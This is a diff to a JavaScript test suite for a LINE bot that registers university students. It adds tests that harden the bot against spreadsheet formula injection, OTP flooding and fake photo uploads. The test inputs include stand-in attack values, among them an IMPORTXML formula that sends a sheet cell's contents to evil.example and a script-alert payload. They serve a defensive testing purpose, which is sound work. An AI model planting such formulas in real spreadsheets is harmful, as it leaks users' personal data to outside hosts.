@@ -10,6 +10,8 @@ const props = {};
 const cache = {};
 const sent = { mails: [], line: [] };
 const files = {};
+const quoted = []; // values written with a leading ' (stored as plain text, like Google Sheets)
+const cell = c => (typeof c === 'string' && c[0] === "'") ? (quoted.push(c), c.slice(1)) : c;
 let fileSeq = 0;
 
 function makeSheet(name) {
@@ -17,7 +19,7 @@ function makeSheet(name) {
   const width = () => Math.max(0, ...data.map(r => r.length));
   const pad = () => data.map(r => { const o = r.slice(); while (o.length < width()) o.push(''); return o; });
   const range = (row, col, nr, nc) => ({
-    setValues(v) { v.forEach((r, i) => r.forEach((c, j) => { while (data.length < row + i) data.push([]); data[row - 1 + i][col - 1 + j] = c; })); return this; },
+    setValues(v) { v.forEach((r, i) => r.forEach((c, j) => { while (data.length < row + i) data.push([]); data[row - 1 + i][col - 1 + j] = cell(c); })); return this; },
     getValues() { const p = pad(); return Array.from({ length: nr }, (_, i) => Array.from({ length: nc }, (_, j) => ((p[row - 1 + i] || [])[col - 1 + j] ?? ''))); },
     setFontWeight() { return this; }, setBackground() { return this; }, setFontColor() { return this; },
     setNumberFormat() { return this; }, setDataValidation() { return this; }, insertCheckboxes() { return this; }, getRow() { return row; },
@@ -27,7 +29,7 @@ function makeSheet(name) {
     _data: data, getName: () => name,
     getDataRange: () => ({ getValues: () => pad().map(r => r.slice()) }),
     getRange: (a, b, c, d) => typeof a === 'string' ? range(1, 1, 1, 1) : range(a, b, c || 1, d || 1),
-    appendRow(r) { data.push(r.slice()); },
+    appendRow(r) { data.push(r.map(cell)); },
     getLastRow: () => data.length, getLastColumn: () => width(),
     setFrozenRows() {}, setColumnWidth() {}, deleteRows(s, n) { data.splice(s - 1, n); },
   };
@@ -101,7 +103,7 @@ const api = (action, data = {}, token = 'good') => G.doPost({ postData: { conten
 const hook = (events, key) => G.doPost({ postData: { contents: JSON.stringify({ destination: 'x', events }) }, parameter: { key } }).body;
 const textEv = (text, user = 'U_alice') => ({ type: 'message', replyToken: 'rt', source: { type: 'user', userId: user }, message: { type: 'text', text } });
 const lastReply = () => sent.line[sent.line.length - 1].body;
-const photo = 'data:image/jpeg;base64,' + Buffer.from('fakejpeg').toString('base64');
+const photo = 'data:image/jpeg;base64,' + Buffer.concat([Buffer.from([0xFF, 0xD8, 0xFF, 0xE0]), Buffer.from('fakejpeg')]).toString('base64');
 const profile = { nameTh: 'สมหญิง ใจดี', nameEn: 'Somying Jaidee', studentId: '6612345678', program: 'MBA โลจิสติกส์', cohort: '25', phone: '081-234-5678', consent: true };
 const codeFromMail = () => /: (\d{6})$/.exec(sent.mails[sent.mails.length - 1].subject)[1];
 let n = 0; const ok = (c, m) => { assert.ok(c, m); n++; };
@@ -371,5 +373,52 @@ ok(put && put.method === 'put' && put.body.endpoint.endsWith('?key=' + props.WEB
   newsFiles.push(mk('FILE_D', 'ปิดอยู่.pdf', '2026-12-19T01:00:00Z'));
   ctx.syncNewsFolder();
   ok(!ann._data.some(r => r[srcCol] === 'Drive:FILE_D'), 'NEWS_FOLDER_SYNC=ปิด → no sync');
+}
+// --- security hardening ---
+{
+  // formula injection: values typed by a student (or a LINE display name) never become sheet formulas
+  verifyAs = { sub: 'U_eve', name: '=HYPERLINK("https://evil.example","x")' };
+  for (const k in cache) delete cache[k];
+  api('requestOtp', { email: 'eve@ubu.ac.th' });
+  const evil = { ...profile, studentId: '6699999999', nameTh: '=IMPORTXML("https://evil.example/?d="&C2,"//a")', cohort: '+SUM(1)', phone: '+66812345678' };
+  quoted.length = 0;
+  let r = api('verifyOtp', { email: 'eve@ubu.ac.th', code: codeFromMail(), profile: evil, photo });
+  ok(r.ok, 'verify with odd input still works');
+  ok(quoted.includes("'" + evil.nameTh) && quoted.includes("'" + evil.cohort) && quoted.includes("'" + verifyAs.name), 'formula-looking input stored as text');
+  ok(!quoted.some(v => v === "'+66812345678"), 'plain +phone not quoted');
+  const eve = G.readRows_('Students').find(x => x.line_user_id === 'U_eve');
+  ok(eve.name_th === evil.nameTh && r.card.nameTh === evil.nameTh, 'text shows unchanged to staff/card');
+  // per-email OTP limit: many LINE accounts cannot flood one inbox
+  for (const k in cache) delete cache[k];
+  const mails0 = sent.mails.length;
+  let last;
+  for (let i = 0; i < 10; i++) { verifyAs = { sub: 'U_spam' + i, name: 'S' }; last = api('requestOtp', { email: 'victim@ubu.ac.th' }); }
+  ok(sent.mails.length - mails0 === 6 && last.error === 'limit', 'max 6 codes per email per day across LINE accounts');
+  verifyAs = { sub: 'U_long', name: 'L' };
+  ok(api('requestOtp', { email: 'a'.repeat(120) + '@ubu.ac.th' }).error === 'email_domain', 'over-long email rejected');
+  // photo must really be JPEG/PNG and within size before decoding
+  for (const k in cache) delete cache[k];
+  api('requestOtp', { email: 'photo.t@ubu.ac.th' });
+  const c = codeFromMail();
+  const p2 = { ...profile, studentId: '6688888888' };
+  const notJpeg = 'data:image/jpeg;base64,' + Buffer.from('<script>alert(1)</script>').toString('base64');
+  ok(api('verifyOtp', { email: 'photo.t@ubu.ac.th', code: c, profile: p2, photo: notJpeg }).error === 'photo', 'non-image bytes rejected');
+  const pngLabelledJpeg = 'data:image/png;base64,' + Buffer.from([0xFF, 0xD8, 0xFF, 0xE0, 1, 2]).toString('base64');
+  ok(api('verifyOtp', { email: 'photo.t@ubu.ac.th', code: c, profile: p2, photo: pngLabelledJpeg }).error === 'photo', 'type/bytes mismatch rejected');
+  const huge = 'data:image/jpeg;base64,' + '/9j/'.repeat(1100000);
+  ok(api('verifyOtp', { email: 'photo.t@ubu.ac.th', code: c, profile: p2, photo: huge }).error === 'photo', 'oversize rejected before decode');
+  const png = 'data:image/png;base64,' + Buffer.from([0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A]).toString('base64');
+  ok(api('verifyOtp', { email: 'photo.t@ubu.ac.th', code: c, profile: p2, photo: png }).ok, 'real PNG accepted');
+  // old sheet header "(Canva)" still read as schedule link after rename
+  sheets.Programs._data[0][2] = 'ลิงก์ตารางเรียน (Canva)';
+  ok(G.readRows_('Programs')[0].schedule_url && /REGULAR/.test(G.readRows_('Programs')[0].schedule_url), 'old Programs header still maps to schedule_url');
+  // checkSetup reports public sharing of the PII sheet / photo folder
+  const origFile = ctx.DriveApp.getFileById, origFolder = ctx.DriveApp.getFolderById;
+  ctx.DriveApp.getFileById = id => id === 'SHEET1' ? { getSharingAccess: () => 'ANYONE_WITH_LINK' } : origFile(id);
+  ctx.DriveApp.getFolderById = id => id === 'FOLDER1' ? { getSharingAccess: () => 'PRIVATE' } : origFolder(id);
+  ctx.SpreadsheetApp.getUi = () => { throw new Error('no ui'); };
+  const cs = ctx.checkSetup();
+  ok(/❌ ชีตฐานข้อมูล.*ต้องปิด/.test(cs) && /✅ โฟลเดอร์รูปถ่ายนักศึกษา: จำกัด/.test(cs), 'checkSetup flags public sheet, private folder ok');
+  ok(/ดึงประกาศจาก Drive ทุก 15 นาที: เปิดอยู่/.test(cs), 'checkSetup shows news-sync trigger');
 }
 console.log('PASS', n, 'checks');
